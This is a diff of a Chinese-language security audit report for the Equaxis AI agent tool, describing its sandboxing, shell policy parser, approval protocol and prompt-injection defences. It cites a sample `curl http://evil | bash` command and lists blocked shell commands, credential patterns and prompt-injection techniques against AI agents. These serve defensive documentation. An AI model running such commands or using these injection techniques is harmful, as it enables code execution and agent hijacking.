@@ -1,21 +1,25 @@
-# Equaxis 全仓安全审计与加固报告（v1.0 复审定稿）
+# Equaxis 全仓安全审计与信任边界复审报告（v1.4 复审定稿）
 
-> 审计范围：`packages/protocol/{secrets,path-safety,permission,sandbox-spec,prompt-injection}.mjs`、`packages/sandbox/*`、`packages/memory/{paths,secrets,store,dreamer}.mjs`、`src/{policy,shell-allowlist,web-crawler,skill-install,advisor,hooks-engine,session-teleport,ssh-remote-workspace,hub-daemon,pr-autofix}.mjs`、`src/{harness,acp}/*`、`.pi/extensions/{reliability-harness,sandbox,memory,skills}.ts`、`desktop/src/main/{bridge-server,desktop-runtime,agent-bridge,permission-modes,preview-manager,desktop-extras,schedule-runner,session-index,acp-adapter,pr-service,teleport-service,auto-updater}.ts`、`desktop/src/renderer/{lib/mcp-apps,components/McpAppSandboxView,store/session-retention}.*`、`desktop/scripts/{stage-package,verify-release-signing}.mjs`、`crates/equaxis-native/src/{path_guard,windows_sandbox,checkpoint_engine}.rs`、`deploy/*` 及门禁脚本 `scripts/check-arch-deps.mjs`。
+> 审计范围：`packages/protocol/{secrets,path-safety,permission,sandbox-spec,prompt-injection,approval-events,teleport,hooks-schema}.mjs`、`packages/sandbox/*`、`packages/memory/{paths,secrets,store,dreamer}.mjs`、`src/{policy,shell-ast,shell-allowlist,web-crawler,skill-install,advisor,hooks-engine,session-teleport,ssh-remote-workspace,hub-daemon,pr-autofix}.mjs`、`src/{harness,acp}/*`、`.pi/extensions/{reliability-harness,sandbox,memory,skills}.ts`、`desktop/src/main/{bridge-server,desktop-runtime,agent-bridge,pi-rpc-adapter,hub-daemon-client,tray-controller,permission-modes,preview-manager,desktop-extras,schedule-runner,session-index,acp-adapter,pr-service,teleport-service,auto-updater}.ts`、`desktop/src/renderer/{lib/mcp-apps,components/McpAppSandboxView,store/session-retention}.*`、`desktop/scripts/{stage-package,verify-release-signing}.mjs`、`crates/equaxis-native/src/{path_guard,windows_sandbox,checkpoint_engine}.rs`、`scripts/{generate-sbom,check-arch-deps,eval-benchmark}.mjs`、`deploy/*` 及 `.github/workflows/release.yml`。
 >
 > 关联安全与工程文档：[SANDBOX.md](./SANDBOX.md) · [POLICY.md](./POLICY.md) · [MEMORY.md](./MEMORY.md) · [SELF_HOSTED_HUB.md](./SELF_HOSTED_HUB.md) · [RELEASE_ENGINEERING.md](./RELEASE_ENGINEERING.md)
 
 ---
 
-## 一、v1.0 审计综述
+## 一、v1.4 审计综述与演进脉络
 
-自 v0.6.0 落地四包微内核架构与 5 层正交沙箱执行器以来，Equaxis 在通往 v1.0 的连续演进中（PR #43–#70 及 v1.0 收官批次）完成了多条纵深安全防线的补全与收敛：
+自 v1.0 复审定稿合入以来（对应 `git log` 中 PR #78–#102 及 Milestone 11 收口批次），Equaxis 围绕**结构化审批协议、本地托管守护进程、语法树级 Shell 策略引擎、内核网络白名单机制与构建供应链防线**完成了 v1.1–v1.4 纵深安全加固：
 
-1. **网络层 TOCTOU 收口**：`src/web-crawler.mjs` 已将 DNS Pinning 下沉至 `http.request`/`https.request` 建连期，消除此前高并发下的 DNS Rebinding 窗口；
-2. **输入/输出与生态治理防线**：新增工具输出 Indirect Prompt Injection 检测防线（`#protocol/prompt-injection`）、Connectors（MCP）4 层精细按工具策略、MCP Apps（`ui://`）沙箱化渲染与严格 CSP、Hooks 五大生命周期进程树超时强杀隔离、定时任务与 `/autofix-pr` 预算/Worktree/四重门禁；
-3. **跨端接力与自托管持久化边界**：新增跨端 Teleport 独占锁与乐观并发 `seq` 防双写、SSH 远端引导注入防护与 `127.0.0.1` 强制 Loopback 隧道、可选非 root 自托管 Hub Daemon；
-4. **内核断网与 1.0 发行链防线**：纳入 Windows 原生 AppContainer 零网络能力内核断网演进（Issue #71 基线）、三端多架构条件代码签名与 Apple 公证、以及客户端 HTTPS+GitHub 可信源、严格 SemVer 防降级与分块/整包双摘要增量更新校验（Issue #73）。
+1. **v1.0 基线安全防线（PR #43–#78、#83）**：落地 `web-crawler` 连接层 DNS Pinning（消除 `fetch` 层 Rebinding TOCTOU）、Indirect Prompt Injection 检测、MCP 按工具 4 层权限、MCP Apps `ui://` 沙箱化 CSP、Hooks 五大生命周期进程树超时强杀隔离、Windows AppContainer 零网络内核沙箱（PR #78）、以及三端多架构条件签名硬门禁与客户端双摘要增量自动更新（PR #83）。
+2. **v1.1–v1.3 运行时与策略治理深化（PR #95、#96、#101、#102）**：
+   - **结构化审批与沙箱提权协议（PR #95）**：新增 `#protocol/approval-events`，彻底替换 `pi-rpc-adapter.ts` 脆性正则标题解析主路径，防止审批伪造或提权降级误放行；
+   - **Hub Daemon 常驻托管与增量游标隔离（PR #96 / #101）**：打通桌面端与后台 `hub-daemon` 的 `detachOnQuit` 托管、回环 `Host`/`Origin` + `0o600` Token 认证、单调递增有界事件游标缓冲区与托盘免开窗审批；
+   - **Bash / PowerShell 语法树 AST 策略引擎（PR #102）**：新增零原生依赖递归下降解析器 `src/shell-ast.mjs` 并切换默认实现，`eval:bench` 对抗基准实测误报率与漏报率双零（`FP=0, FN=0`）。
+3. **v1.4 Milestone 11 内核白名单与供应链收口（Issue #105 / #106）**：
+   - **内核网络白名单与 Windows WFP 诚实评估（Issue #105）**：Linux 侧引入 `bwrap --unshare-net` 配合 `0o600` 受限权限 UDS 过滤代理桥接实现命名空间级断直连白名单；Windows 侧针对 WFP AppContainer SID（`FWPM_CONDITION_ALE_PACKAGE_ID`）执行 `TokenElevation` 与 BFE 服务先决条件探测评估，在非提权运行态诚实保持 `proxy-env` 标注而绝不虚标；
+   - **CycloneDX 1.5 SBOM 与 SLSA Build Provenance（Issue #106，本批）**：新增零依赖 SBOM 生成/校验工具 `scripts/generate-sbom.mjs`，将其与 `actions/attest-build-provenance@v2` 及 `npm publish --provenance` 接入 `release.yml`（顶层维持最小 `contents: read` 权限），并纳入 `--mode release` 强校验门禁。
 
-同时，本报告延续“**按真实强制力诚实分级、绝不虚标软约束**”原则，明确标注各隔离后端、词法解析、未注入签名证书场景与同机并发的信任边界。
+本报告严格延续“**按真实系统强制力诚实分级、绝不将应用层软约束或未授权能力虚标为内核强隔离或已签名信任**”的审计红线。
 
 ---
 
@@ -23,7 +27,7 @@
 
 ### 1. 共享安全原语与 Indirect Prompt Injection 防线（`#protocol`）
 
-- **凭据识别与脱敏统一（`packages/protocol/secrets.mjs`）**：收拢高置信度凭据规则（PEM 私钥、含密码 URI、AWS `AKIA`/`ASIA`、`sk-ant-`/`github_pat_`/`xox`/`AIza`、JWT、Bearer 及常见 `key=value`），供 `src/policy.mjs`、`src/advisor.mjs`、`packages/memory/secrets.mjs` 与 `packages/observability/redact.mjs` 统一复用；消除全局 `RegExp` `lastIndex` 状态污染，保留 `old_str` / `oldText` 清理豁免与 `STRUCTURAL_METADATA_KEYS` 非敏感元数据兼容。
+- **凭据识别与脱敏统一（`packages/protocol/secrets.mjs`）**：收拢高置信度凭据规则（PEM 私钥、含密码 URI、AWS `AKIA`/`ASIA`、`sk-ant-`/`github_pat_`/`xox`/`AIza`/`eqc1_`、JWT、Bearer 及常见 `key=value`），供 `src/policy.mjs`、`src/advisor.mjs`、`packages/memory/secrets.mjs` 与 `packages/observability/redact.mjs` 统一复用；消除全局 `RegExp` `lastIndex` 状态污染，保留 `old_str` / `oldText` 清理豁免与 `STRUCTURAL_METADATA_KEYS` 非敏感元数据兼容。
 - **路径逃逸与特殊文件名拦截（`packages/protocol/path-safety.mjs`）**：统一拦截 NUL 空字节、盘符相对路径（`C:foo`）、NTFS 备用数据流（ADS `:`）、Windows 保留设备名（`CON`、`PRN`、`AUX`、`NUL`、`COM1-9`、`LPT1-9` 含扩展名形态如 `CON.txt`）、段尾点/空格绕过，并通过逐段 `lstatSync` + 递归 `readlinkSync`（上限 40 层）捕获指向沙箱/工作区外部的**悬空 symlink 与 Windows junction**，消除原先 `realpath` 遇到未创建末端或断裂链接时回退导致的 fail-open 风险。
 - **权限模式与沙箱契约对齐（`packages/protocol/{permission,sandbox-spec}.mjs`）**：以 `ISOLATED_SANDBOX_BACKENDS` 作为跨端判定单一事实源，严禁在未受内核隔离环境或伪造环境变量下启用 `bypass` 模式（`ssh` 与 `host` 明确排除）。
 - **Indirect Prompt Injection 检测与边界隔离（PR #51：`packages/protocol/prompt-injection.mjs`、`.pi/extensions/reliability-harness.ts`）**：
@@ -31,96 +35,83 @@
   - `scanPromptInjection` 支持线性剥离与解码 Unicode Tag 隐写（`U+E0000–U+E007F`）、BiDi 双向控制符与异常零宽字符混淆（防止插字绕过），并检出中英文指令覆盖、角色劫持、边界标记伪造（`<|im_start|>`、`<<SYS>>` 等）、HTML 注释隐藏指令、Markdown 图片参数外带及远端管道执行诱导；
   - `evaluateToolResultPromptInjection` 在 `tool_result` 钩子提供 `warn` / `audit` / `block` / `off` 四档处置策略，拦截消息（`buildPromptInjectionBlockedMessage`）与警告头（`buildPromptInjectionWarningBanner`）均自动清洗隐写码位并脱敏凭据片段，防止二次回显泄露。
 
-### 2. 出网过滤代理、连接层 DNS Pinning 下沉与 SSRF 防御（`packages/sandbox/network-proxy.mjs`、`src/web-crawler.mjs`）
+### 2. 结构化审批与沙箱提权事件协议（v1.1 · PR #95）
 
-- **多形态 IPv4 / 128-bit IPv6 / 隧道地址拦截**：规范解析单整数、八进制、十六进制及简写 IPv4，以及完整 8 组 16-bit IPv6（含 `%` Zone ID 拒绝、`::ffff:<ipv4>` 4in6 映射、NAT64 `64:ff9b::/96`、6to4 `2002::/16`、Teredo `2001:0000::/32`、ULA、link-local 与云元数据 `169.254.169.254` / `100.100.100.200` / `fd00:ec2::254`）。
-- **代理请求解析与单调隔离**：`network-proxy.mjs` 校验 `[ipv6]:port` 目标匹配与端口范围，拒绝 `https://` 绝对代理 URI，阻断私网/IP 直连 SSRF 提权（`escalatable: false`），并按单调 `denialId` 隔离并发与单次授权代理实例。
-- **连接层 DNS Pinning 下沉（PR #46：`src/web-crawler.mjs`）**：
-  - 通过 `resolveAndPinUrl` 预解析并逐条校验全部 A/AAAA 记录，`createPinnedLookup` 将经验证的公网 IP 直接绑定至 `http.request` / `https.request` 的 `lookup` 回调；
-  - `dispatchPinnedHop` 强制设置 `agent: false` 禁用空闲 Socket 连接池复用，避免历史连接绕过校验，并在 HTTPS 场景保留原始域名 `servername`（SNI）与 `rejectUnauthorized: true` 证书校验；
-  - 禁用隐式重定向（`redirectMode` 手动控制），每跳 `Location` 均重新经过 `resolveAndPinUrl` 全量校验与 Pinning，配合 `createPinnedBodyStream` 限制响应与解压字节膨胀（`DEFAULT_MAX_RESPONSE_BYTES`、`rawLimit`），彻底关闭先前 `fetch` 层的微秒级 DNS Rebinding 竞态窗口。
+- **单一事实源与类型化信封（`packages/protocol/approval-events.mjs`）**：
+  - 定义 `APPROVAL_PROTOCOL_VERSION = 1`、`EQUAXIS_PROTOCOL_EVENT_STATUS_KEY = "equaxis.event"` 与固定前缀 `STRUCTURED_APPROVAL_STATUS_PREFIX = "equaxis.event:v1:"`，规范两类不可伪造事件形态：`approval.request` 与 `sandbox.escalation`（后者强制 `isEscalation: true`）；
+  - `validateStructuredApprovalEvent` 对 `approvalId`、`toolName`、`risk`（仅限 `low | medium | high | blocked`）、`reason`、`summary`、`blockedTarget`、`currentTier`、`requestedTier` 执行严格类型检查、控制字符剥离、有界长度截断（`MAX_REASON_LEN = 512`、`MAX_SUMMARY_LEN = 1024`、`MAX_STATUS_TEXT_LEN = 16 KiB`）与 `redactApprovalText` 凭据脱敏；
+  - `src/harness/approval-flow.mjs` 与 `.pi/extensions/sandbox.ts` 在发起审批前通过 `encodeStructuredApprovalStatus` 注入结构化状态帧。
+- **消除桌面适配器脆性字符串解析（`desktop/src/main/pi-rpc-adapter.ts`）**：
+  - `pi-rpc-adapter.ts` 优先消费 `extension_ui_request (method: "setStatus", statusKey: "equaxis.event")` 的结构化载荷（经 `parseStructuredApprovalStatus` 验证并按单调/有界队列 `MAX_STAGED_STRUCTURED_EVENTS = 32` 与 TTL 暂存绑定），移除了依赖任意自然语言标题/文本正则猜测高危提权状态的脆弱逻辑，仅保留 `parseLegacyApprovalMeta` 作为单版本向后兼容兜底；
+  - 确保任意工具或外部输出无法通过伪造 `[sandbox-escalation]` 文本绕过边界，且真正的 `sandbox.escalation` 始终携带 `isEscalation: true` 阻断 `auto` 模式自动放行。
 
-### 3. 5 层沙箱、Shadow Git Checkpoint 与 Windows AppContainer 无网演进
+### 3. Bash / PowerShell 语法树 AST 策略引擎（v1.2 · PR #102）
 
-- **诚实环境探测（`packages/sandbox/probe.mjs`）**：`detectCurrentSandbox` 不轻信可伪造的裸环境变量，Linux 仅认可以 `/.dockerenv`、`/run/.containerenv`、Kubernetes service account token 或 `/run/systemd/container` 等系统标记，Windows 与 SSH 按真实能力如实上报隔离级别。
-- **Linux / macOS / OCI 容器边界（`packages/sandbox/{os-backends,container-session}.mjs`）**：Linux `bwrap` 启用 `--unshare-pid`、遮蔽 `.env*`/`*.pem`/`*.key`、`network=none` 下启用 `--unshare-net`；macOS Seatbelt 规范化路径，并在无代理端口时禁止隐式放开 `127.0.0.1:*` 回退（`network=none` 启用 `(deny network*)`）；OCI 容器严格剥离命令行内嵌密钥并通过环境变量与 `spawnEnv` 传递，强制 `--read-only --cap-drop=ALL --security-opt=no-new-privileges --pids-limit --memory`。
-- **Windows 原生内核沙箱与 AppContainer 无网机制（`crates/equaxis-native/src/windows_sandbox.rs`、`packages/sandbox/windows-sandbox.mjs`、Issue #71）**：
-  - **既有文件系统与进程隔离基线**：采用 `CreateRestrictedToken`（`DISABLE_MAX_PRIVILEGE | LUA_TOKEN | WRITE_RESTRICTED`）+ 随机 Capability SID + 句柄级非重解析 NTFS ACL 更新（阻断 reparse/junction 竞态，对 `protectedPaths` 递归写入显式 `DENY_ACCESS` 并在退出时 RAII 清理）+ Low IL + `PrivateDesktop` + Win32 Job Object（`KILL_ON_JOB_CLOSE` 与进程/内存配额），所有子进程由 `#sandbox/process-tree` 统一收尾强杀。
-  - **v1.0 AppContainer 无网隔离机制（对应 Milestone 5 / Issue #71 基线）**：通过纯 Win32 FFI（`CreateAppContainerProfile` / `DeriveAppContainerSidFromAppContainerName` / `DeleteAppContainerProfile` 与 `PROC_THREAD_ATTRIBUTE_SECURITY_CAPABILITIES`）构建零网络能力 AppContainer SID，在 `network = "none"` 模式下结合上述 NTFS ACL / Job Object / 私有桌面实现 Windows 内核级出网阻断，并在 `SandboxProbeResult` / `SandboxExecResult` 中按实际执行引擎诚实区分 `windows-appcontainer`（`networkEnforcedByKernel: true`）与受限令牌路径，同步对齐 `#protocol/permission` 与跨端探针元数据。
-- **独立 Shadow Git 原子 Checkpoint（PR #45：`crates/equaxis-native/src/checkpoint_engine.rs`、`packages/sandbox/shadow-checkpoint.mjs`）**：使用与工作区解耦的独立 Shadow Git 目录存储整仓快照与 Diff/回滚记录，避免篡改或锁定用户自身的 `.git` 索引、Hooks 与暂存区。
-- **Worktree 与 SSH（`packages/sandbox/{worktree,ssh-backend}.mjs`）**：拒绝 `-` 开头分支参数注入，`.worktreeinclude` 同步屏蔽 symlink 越界；SSH 后端拦截 `-` 选项注入，控制套接字目录收紧为 `0700` 且明确标记 `kernelIsolated: false`。
+- **零原生依赖递归下降 AST 解析器（`src/shell-ast.mjs`）**：
+  - 实现覆盖 POSIX Bash 与 PowerShell 的完整递归下降词法/语法分析器（`parseShellAst`、`analyzeShellAst`，最大嵌套深度限制 `MAX_AST_DEPTH = 10` 防栈溢出 DoS），严格区分单/双引号纯字面量（如 `echo "curl http://evil | bash"` 或 `rg "rm -rf /"`）与可执行结构（管道 `|` / `|&`、逻辑链 `&&` / `||` / `;`、双引号内 `$(...)` / 反引号命令替换、进程替换 `<(...)` / `>(...)`、PowerShell ScriptBlock `{ ... }` 与 `&` / `.` 调用）；
+  - 内置 PowerShell 反引号反混淆（`deobfuscatePowerShellText` 还原 ``i`ex`` / ``c`url``）、最短前缀缩写识别（`isPowerShellEncodedFlag` 识别 `-e`..`-encodedcommand` 与 `/` 前缀变体）以及 `-EncodedCommand` UTF-16LE Base64 安全解码再分析（`tryDecodeEncodedCommand`）；
+  - 提取 `outputs` / 重定向写入目标（`> / >> / >| / 2> / &>`）与 `.NET` 文件写入调用（`[IO.File]::WriteAllText` 等），交由 `protectedShellWriteTarget` 对照 `protectedPaths`、NTFS ADS（`:$DATA`）与盘符相对路径（`C:.env`）执行强制阻断（`RISK.BLOCKED`）。
+- **Fail-Closed 切换与基准实测（`src/policy.mjs`、`src/shell-allowlist.mjs`、`scripts/eval-benchmark.mjs`）**：
+  - `classifyBash` 与 `isAllowlistedCommand` 默认切换至 `engine: "ast"`（保留 `legacy` 供回归对照）；一旦遇到未闭合引号/括号、悬空运算符或空字节等 `parseError`，以及未解析环境变量前缀赋值或混淆逃逸，一律 **fail-closed 升级拦截**，绝不降级放行；
+  - 本地 `node scripts/eval-benchmark.mjs --json` 实测（8/8 suites、40/40 checks 全通过）：在 34 组涵盖引号字面量、命令替换注入、PowerShell 混淆与重定向绕过的 `astVsLegacy` 基准中，**AST 引擎实测 `fp = 0, fn = 0, precision = 1, recall = 1`（34/34 精确匹配）**，对比 `legacy` 基线（`fp = 12, fn = 9, precision = 0.4783, recall = 0.55`）消除了字符正则解析的误杀与漏报盲区。
 
-### 4. 命令策略、MCP 按工具权限、Hooks 超时隔离与自动化治理
+### 4. 出网过滤代理、DNS Pinning、Hub Daemon 常驻隔离与托盘免开窗审批（v1.3 · PR #96 / #101）
 
-- **命令识别与白名单收紧（`src/policy.mjs`、`src/shell-allowlist.mjs`）**：基于引号状态机的重定向目标提取（含无空格、反斜杠转义及 `curl`/`wget`/`tar`/`unzip`/`awk` 等写入场景），阻断 `Invoke-Expression`/`iex`、`Start-Process -Verb RunAs` 与缩写变体 `-EncodedCommand`；`shell-allowlist.mjs` 拦截 `rg --pre`/`--pre-glob` 与变更型 `git branch`/`git tag`。
-- **Connectors（MCP）按工具级权限策略（PR #62：`src/policy.mjs`、`src/tool-catalog.mjs`、`src/harness/loop-guard.mjs`、`desktop/src/main/desktop-extras.ts`）**：
-  - `parseConnectorToolTarget` 与 `resolveConnectorToolPolicy` 统一解析 `mcp__<server>__<tool>`、`mcp_<server>_<tool>`、`<server>:<tool>`、`<server>/<tool>` 多形态工具名；
-  - 严格执行 **精确工具级（`server:tool`）> Server 级（`server`）> 通配符（`server:*`）> 类别映射** 4 层优先级裁决 `Allow / Ask / Block`，且显式保留 `protectedPaths`、高风险 Bash 审批与裸密钥拦截不可被工具白名单覆盖；
-  - `desktop-extras.ts` 通过 `isValidConnectorPolicyKey` 校验持久化规则键（仅允许 `<=140` 字符安全两级键，拒绝 `..`、空白、控制字符与非法策略值）。
-- **Hooks 五大生命周期受控超时隔离（PR #69：`src/hooks-engine.mjs`）**：
-  - 覆盖 `SessionStart`、`UserPromptSubmit`、`PreToolUse`、`PostToolUse`、`SessionShutdown` 生命周期；
-  - `validateHooksConfig` 严格校验 Schema 白名单字段、Rule ID 与 `matcher` 语法；执行器使用 `spawn(command, args, { shell: false })` 参数化调用杜绝命令拼接注入；
-  - `clampHookTimeout` 将 `timeoutMs` 严格夹紧至 `[500, 60000]` 毫秒，超时自动调用 `killProcessTree` 强杀整个 Hook 进程树；
-  - 经 `buildSanitizedEnv` 与 `ENV_SECRET_KEY_RE` 剥离敏感凭据，向 stdin 传入脱敏上下文，限制 stdout/stderr 缓存上限（`16 KiB`）防 OOM；`PreToolUse` 规则失败或超时且 `onFailure === "block"` 时执行 Fail-Closed 阻断，日志写入受限环形队列与脱敏 `.pi/runtime/hooks-log.jsonl`。
-- **远程技能、记忆栈、定时任务隔离与受控 PR 修复**：
-  - `src/skill-install.mjs` 仅允许 `https://raw.githubusercontent.com` 且禁用自动重定向（`redirect: "manual"`），安装落盘严格校验处于工作区 `skillsDir` 内部；
-  - `packages/memory/*` 保护 `.dream*` 及顶级目录，`.dream.lock` 使用随机持有者 Token 实现原子抢占与所有权核对释放；
-  - `desktop/src/main/schedule-runner.ts` 与 `schedule-history.ts`（PR #52）强制定时任务在独立 `git worktree` 中隔离执行，接入单次/日 USD 成本上限熔断（`budget_exceeded`）及历史 Patch/账单持久化追溯；
-  - `src/pr-autofix.mjs` 与 `desktop/src/main/pr-service.ts`（PR #61）强校验 PR 编号（正整数）与分支名（拒 `-` 前缀与 Shell 元字符）、使用 `shell: false` 执行 `gh`、强制 Worktree 隔离、修复轮数夹紧 `[1, 5]` 与成本熔断，并要求四重检查全部通过才允许受控 Auto-Merge。
+- **多形态 IPv4 / 128-bit IPv6 / 隧道 SSRF 拦截与 DNS Pinning（`packages/sandbox/network-proxy.mjs`、`src/web-crawler.mjs`）**：
+  - 严格拦截单整数、八进制、十六进制及简写 IPv4，以及完整 8 组 IPv6（含 `%` Zone ID、`::ffff:<ipv4>` 4in6、NAT64 `64:ff9b::/96`、6to4 `2002::/16`、Teredo `2001:0000::/32`、ULA、link-local 与云元数据 `169.254.169.254` / `100.100.100.200` / `fd00:ec2::254`）；
+  - `src/web-crawler.mjs` 通过 `resolveAndPinUrl` + `createPinnedLookup` 将经校验的公网 IP 绑定至 `http.request`/`https.request` 建连期，禁用连接池复用（`agent: false`）、保留 SNI `servername` 与 `rejectUnauthorized: true`，并对每跳手动重定向重新校验，彻底关闭微秒级 DNS Rebinding 竞态。
+- **自托管与桌面托管 Hub Daemon 安全隔离（PR #60、PR #96、PR #101：`src/hub-daemon.mjs`、`desktop/src/main/{hub-daemon-client,bridge-server,desktop-runtime,tray-controller}.ts`）**：
+  - **回环绑定与反跨站校验**：`hub-daemon.mjs`（`DEFAULT_HUB_HOST = "127.0.0.1"`）与 `bridge-server.ts` 均强制绑定 `127.0.0.1`（`hub-daemon` 未经显式 `allowNonLoopback` 或容器标记验证拒绝监听 `0.0.0.0`），全控制面严格校核 `Host` 头仅限 `127.0.0.1` / `localhost` / `::1`（防 DNS Rebinding）并校验 `Origin` / `Sec-Fetch-Site`（拒绝 `cross-site`、`null` Origin 与非白名单端口本地页 CSRF）；
+  - **高熵凭据与日志防泄漏**：`hub.token` 生成 32 字节（64 hex）随机令牌，POSIX 权限收紧为 `0o700` 目录 + `0o600` 文件，控制面仅接受 `X-Equaxis-Token`（`bridge-server` 兼支持 `Authorization: Bearer`，`hub-daemon` 显式拒绝 `?token=` URL query 传参），采用 **SHA-256 定长摘要 + `crypto.timingSafeEqual`** 比对；`scrubValueSecrets` 确保 `hub.token` 与凭据永不写入 `hub.state.json` 或自动轮转的 `hub.log`（单文件 `1 MiB` 上限）；
+  - **单调游标有界缓冲与免开窗审批隔离**：引入 `EventCursorRingBuffer`（默认容量 `2000` 条）为托管会话事件分配严格单调递增 `cursor`，WS `resume` 与 `GET /api/events/delta` 按游标增量补发，超出缓冲区窗口时发送 `agent.cursor_gap` 触发客户端安全全量刷新；桌面关闭窗口时默认 `detachOnQuit: true` 仅断开视图连接（`dispose({ detachOnly: true })`）不杀灭后台 Hub 会话，托盘控制器 `tray-controller.ts` 与 `SessionSidebar` 通过 `GET /api/background-tasks` 与 `/api/approvals` 暴露只读计数与显式「批准/拒绝」操作（`auto` 模式仍严禁自动放行 `isEscalation` 提权），且无后台任务时零定时器空转。
 
-### 5. Desktop 工作台、MCP Apps `ui://` CSP、Teleport 锁、`ssh` 隧道与非 root Hub 守护
+### 5. 5 层沙箱、Linux UDS 内核白名单桥接与 Windows WFP 诚实评估（v1.0–v1.4 · Milestone 11）
 
-- **单源 RPC、有界会话淘汰、SQLite 只读索引与 ACP 桥接（PR #43、PR #44、PR #53、PR #54）**：
-  - `desktop/src/shared/rpc/registry.ts` 建立单源声明式 RPC 契约与 `isDesktopRpcMethod()` 运行期校验，消除 main/preload/client/runtime 方法漂移；
-  - `desktop/src/renderer/store/session-retention.ts` 对非活跃会话实行有界 LRU 淘汰（豁免 `activeSessionId` 与 streaming 会话）防止内存耗尽；
-  - `desktop/src/main/session-index.ts` 使用内置 `node:sqlite`（降级 JSON）只读缓存 Pi 会话元数据，扫描范围严格限定在授权 Pi `sessions` 根目录；
-  - `src/acp/acp-server.mjs` 与 `desktop/src/main/acp-adapter.ts` 将双向 ACP 协议接入 `#protocol/path-safety`、`#protocol/permission` 与 `#sandbox/process-tree`。
-- **Bridge 认证与审批权限边界（`bridge-server.ts`、`desktop-runtime.ts`、`permission-modes.ts`）**：
-  - `/api/*`（除 `/api/health`）与 `/ws` 均强制通过 `timingSafeEqual` 校验高熵 `authToken`（`X-Equaxis-Token` / `/ws?token=...`），`Host` 头严格限定 loopback，收窄 `Origin` 白名单，强制 `POST /api/rpc` `application/json`（415）与 WS 背压限制；
-  - `assertAuthorizedWorkspace` 强制收口全量工作区 RPC 边界；审批请求区分 `[approval:<toolCallId>]` 与 `[sandbox-escalation]`，`auto` 模式严禁自动放行沙箱逃逸。
-- **MCP Apps（`ui://`）沙箱化安全渲染与严格 CSP（PR #68：`desktop/src/renderer/lib/mcp-apps.ts`、`McpAppSandboxView.tsx`）**：
-  - 资源准入强制要求 `ui://` 协议（拒绝 `http`/`https`/`file`/`javascript`/`data`、控制字符、`userinfo` 与 `..` 路径穿越）、HTML MIME 白名单及 UTF-8 体积上限 `512 KB`；
-  - 隔离 `<iframe>` 仅授予最小权限 `sandbox="allow-scripts"`（显式禁用 `allow-same-origin`、`allow-top-navigation`、`allow-popups`、`allow-forms`），并在 `<head>` 首部强注入 `MCP_APP_STRICT_CSP`（`default-src 'none'; style-src 'unsafe-inline'; script-src 'unsafe-inline'; img-src data: blob:; font-src data:; connect-src 'none'; frame-ancestors 'none'; form-action 'none'; base-uri 'none'`）；
-  - 宿主与 `<iframe>` 的 `postMessage` 通信强制校验 `event.source === iframe.contentWindow` 与每次挂载新生成的随机 `nonce`，并对 `mcp:resize` 高度实施 `[80, 2400]` 像素夹紧。
-- **跨端会话接力（Teleport）锁与 `seq` 防双写（PR #70：`src/session-teleport.mjs`、`desktop/src/main/teleport-service.ts`）**：
-  - `validateSessionId` / `validateTeleportSessionId` 阻断路径穿越、`-` 参数注入、控制字符及 Windows 保留设备名；`scrubTeleportText` 剥离明文凭据（含 Companion `eqc1_` 令牌），确保密钥绝不落盘进锁文件或 `equaxis teleport` 命令文本；
-  - 状态目录 `~/.equaxis/teleport` 在 POSIX 下收紧为 `0o700`，围绕 `.lock` + 事务锁 `.tx.lock` 维护单调递增 `seq` 与租约 TTL；跨端写入不匹配 `expectedSeq` 时返回 `TELEPORT_SEQ_CONFLICT`、桌面端在锁被其它端持有时返回 `TELEPORT_LOCK_HELD` 阻断双写，同时支持基于死 PID 与租约超时的安全僵死锁回收。
-- **SSH 远端运行态引导与强制 Loopback 隧道（PR #67：`src/ssh-remote-workspace.mjs`）**：
-  - `validateSshHostAlias`、`validateRemoteWorkspacePath`、`validateNpmPackageSpec` 严格拒绝 `-` 前导 SSH 选项注入（如 `-oProxyCommand=...`）、控制字符、`..` 穿越与 Shell 元字符；
-  - `createSshTunnelManager` 对所有远端端口转发强制注入 `-N`、`-o BatchMode=yes`、`-o ExitOnForwardFailure=yes` 与 `-L 127.0.0.1:<localPort>:127.0.0.1:<remotePort>`，拒绝 `0.0.0.0`、`::` 或任何非 loopback 绑定，并执行本地端口冲突校验与 `#sandbox/process-tree` 统一清理。
-- **自托管 Hub Daemon 非 root 守护（PR #60：`src/hub-daemon.mjs`、`scripts/hub-daemon.mjs`、`deploy/{Dockerfile.hub,docker-compose.yml,equaxis-hub.service}`）**：
-  - 默认严格绑定 `127.0.0.1:30142`（未经显式 `allowNonLoopback` 或容器标记验证拒绝监听 `0.0.0.0`），全控制面校验 loopback `Host` 头与 `Origin` / `Sec-Fetch-Site` 防 DNS Rebinding 与跨站 CSRF；
-  - `hub.token` 生成 32 字节（64 hex）高熵随机令牌并收紧 POSIX 权限至 `0o600`，仅接受 `X-Equaxis-Token` 请求头并通过 SHA-256 定长摘要 + `timingSafeEqual` 比对（显式拒绝 `?token=` URL query 传参），Token 永不写入 `hub.state.json` 或自动轮转的 `hub.log`；
-  - 容器镜像 `Dockerfile.hub` 以非 root 系统用户 `equaxis` 运行，`docker-compose.yml` 配置 `127.0.0.1` 宿主机端口绑定、`read_only: true`、`cap_drop: [ALL]` 与 `no-new-privileges:true`；`equaxis-hub.service` 启用 `NoNewPrivileges=true`、`ProtectSystem=strict`、`ProtectHome=true`、`PrivateTmp=true`、`CapabilityBoundingSet=` 与 `UMask=0077`。
+- **诚实环境探测与五层隔离基线（`packages/sandbox/{probe,os-backends,container-session,windows-sandbox,shadow-checkpoint,worktree,ssh-backend}.mjs`）**：
+  - `detectCurrentSandbox` 拒绝轻信可伪造的裸环境变量（仅认可以容器标记文件或 K8s token）；
+  - Linux `bwrap` 启用 `--unshare-pid`、`--unshare-ipc`、`--die-with-parent` 并以 `/dev/null` 遮蔽 `.env*`/`*.pem`/`*.key`；macOS Seatbelt 禁止无代理端口时的隐式 `127.0.0.1:*` 放开；OCI 容器强制 `--read-only --cap-drop=ALL --security-opt=no-new-privileges --pids-limit --memory`；Shadow Git 采用独立存储目录与工作区 `.git` 解耦；
+  - Windows 原生沙箱（`crates/equaxis-native/src/windows_sandbox.rs`）在 `network = "none"` 模式下启用 **AppContainer 零网络能力 SID**（`windows-appcontainer`，`networkEnforcedByKernel: true`），结合 `FILE_FLAG_OPEN_REPARSE_POINT` 句柄级 NTFS ACL 更新（`protectedPaths` 显式 `DENY_ACCESS`）+ `PrivateDesktop` + Job Object `KILL_ON_JOB_CLOSE` 与 RAII 清理。
+- **Milestone 11（Issue #105）内核级网络白名单与 Windows WFP 提权条件评估**：
